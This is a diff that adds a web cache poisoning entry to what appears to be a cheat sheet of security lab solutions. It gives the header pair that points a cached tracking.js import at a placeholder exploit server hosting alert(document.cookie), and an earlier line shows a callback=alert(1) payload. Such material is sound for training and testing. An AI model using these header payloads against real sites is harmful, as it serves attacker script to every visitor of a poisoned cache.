@@ -711,6 +711,25 @@ callback=alert(1)
 
 ---
 
+### Web cache poisoning with multiple headers
+
+**Methodology:** `X-Forwarded-Scheme: nothttps` triggers a 302 redirect to HTTPS, and when combined, `X-Forwarded-Host` controls the redirect's host. Together they build the `/resources/js/tracking.js` import URL pointing at your exploit server. Cache the response so victims load your JS.
+
+**Payload(s):**
+
+Both headers together (poison `tracking.js` import):
+```
+X-Forwarded-Host: YOUR-EXPLOIT-SERVER-ID.exploit-server.net
+X-Forwarded-Scheme: nothttps
+```
+
+Malicious JS hosted at `/resources/js/tracking.js` on exploit server:
+```
+alert(document.cookie)
+```
+
+---
+
 ## Insecure deserialization
 
 ### Arbitrary object injection in PHP
